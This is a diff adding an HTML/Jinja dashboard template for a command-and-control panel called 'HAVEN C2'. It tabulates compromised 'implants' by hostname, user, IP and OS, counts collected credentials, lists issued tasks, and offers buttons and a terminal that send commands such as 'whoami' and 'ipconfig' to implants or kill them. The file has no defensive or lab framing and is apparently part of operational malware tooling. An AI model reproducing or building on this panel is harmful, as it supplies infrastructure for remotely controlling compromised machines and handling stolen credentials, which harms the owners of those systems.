@@ -1,0 +1,143 @@
+<!-- dashboard.html — Main dashboard page -->
+
+{% extends "base.html" %}
+
+{% block title %}Dashboard{% endblock %}
+
+{% block content %}
+<div class="page-header">
+    <h1>Dashboard</h1>
+    <span class="timestamp" id="timestamp">Loading...</span>
+</div>
+
+<!-- Stats -->
+<div class="stats-grid">
+    <div class="stat-card">
+        <div class="number" id="stat-total">0</div>
+        <div class="label">Total Implants</div>
+    </div>
+    <div class="stat-card success">
+        <div class="number" id="stat-active">0</div>
+        <div class="label">Active</div>
+    </div>
+    <div class="stat-card info">
+        <div class="number" id="stat-tasks">0</div>
+        <div class="label">Tasks</div>
+    </div>
+    <div class="stat-card warning">
+        <div class="number" id="stat-credentials">0</div>
+        <div class="label">Credentials</div>
+    </div>
+</div>
+
+<!-- Implants -->
+<div class="card">
+    <div class="card-header">
+        <h2>Active Implants</h2>
+        <span class="badge" id="implant-count">{{ implants|length }}</span>
+    </div>
+    <div class="table-wrapper">
+        <table>
+            <thead>
+                <tr>
+                    <th>ID</th>
+                    <th>Hostname</th>
+                    <th>Username</th>
+                    <th>IP</th>
+                    <th>OS</th>
+                    <th>Status</th>
+                    <th>Actions</th>
+                </tr>
+            </thead>
+            <tbody id="implant-table-body">
+                {% for implant in implants %}
+                <tr>
+                    <td><code>{{ implant.id[:8] }}</code></td>
+                    <td>{{ implant.hostname or 'N/A' }}</td>
+                    <td>{{ implant.username or 'N/A' }}</td>
+                    <td>{{ implant.ip or 'N/A' }}</td>
+                    <td>{{ implant.os or implant.platform or 'N/A' }}</td>
+                    <td><span class="status status-{{ implant.status }}">{{ implant.status or 'unknown' }}</span></td>
+                    <td>
+                        <button class="btn btn-sm btn-primary" onclick="executeCommand('{{ implant.id }}', 'whoami')">whoami</button>
+                        <button class="btn btn-sm btn-primary" onclick="executeCommand('{{ implant.id }}', 'ipconfig')">ipconfig</button>
+                        <button class="btn btn-sm btn-danger" onclick="killImplant('{{ implant.id }}')">✕</button>
+                    </td>
+                </tr>
+                {% endfor %}
+            </tbody>
+        </table>
+    </div>
+</div>
+
+<!-- Tasks -->
+<div class="card">
+    <div class="card-header">
+        <h2>Recent Tasks</h2>
+        <span class="badge">{{ tasks|length }}</span>
+    </div>
+    <div class="table-wrapper">
+        <table>
+            <thead>
+                <tr>
+                    <th>ID</th>
+                    <th>Implant</th>
+                    <th>Command</th>
+                    <th>Status</th>
+                    <th>Time</th>
+                </tr>
+            </thead>
+            <tbody id="task-table-body">
+                {% for task in tasks %}
+                <tr>
+                    <td>{{ task.id }}</td>
+                    <td><code>{{ task.implant_id[:8] if task.implant_id else 'N/A' }}</code></td>
+                    <td>{{ task.command or 'N/A' }}</td>
+                    <td><span class="status status-{{ task.status }}">{{ task.status or 'pending' }}</span></td>
+                    <td>{{ task.issued|timestamp if task.issued else 'N/A' }}</td>
+                </tr>
+                {% endfor %}
+            </tbody>
+        </table>
+    </div>
+</div>
+
+<!-- Terminal -->
+<div class="card">
+    <div class="card-header">
+        <h2>Terminal</h2>
+        <span class="badge">⌨️</span>
+    </div>
+    <div class="terminal" id="logs">
+        <div class="log-entry log-info">
+            <span class="log-time">[{{ now|time }}]</span>
+            <span class="log-message">Connected to HAVEN C2 v{{ version }}</span>
+        </div>
+        <div class="log-entry log-info">
+            <span class="log-time">[{{ now|time }}]</span>
+            <span class="log-message">Type a command, or use the buttons above</span>
+        </div>
+    </div>
+    <div style="margin-top: 10px; display: flex; gap: 8px;">
+        <input type="text" id="terminal-input" placeholder="task &lt;implant&gt; &lt;command&gt; e.g. task abc whoami" style="flex:1; padding: 8px 12px; background: #0a0a12; border: 1px solid #1a1a2a; border-radius: 6px; color: #e0e0e0; font-family: 'Consolas', monospace;">
+        <button class="btn btn-primary" onclick="document.getElementById('terminal-input').dispatchEvent(new KeyboardEvent('keydown', {key: 'Enter'}))">Send</button>
+    </div>
+</div>
+{% endblock %}
+
+{% block scripts %}
+<script>
+document.addEventListener('DOMContentLoaded', function() {
+    // Setup quick action buttons
+    document.querySelectorAll('[data-command]').forEach(btn => {
+        btn.addEventListener('click', function() {
+            const implantId = this.dataset.implant;
+            const command = this.dataset.command;
+            if (implantId && command) {
+                window.executeCommand(implantId, command);
+            }
+        });
+    });
+});
+</script>
+{% endblock %}
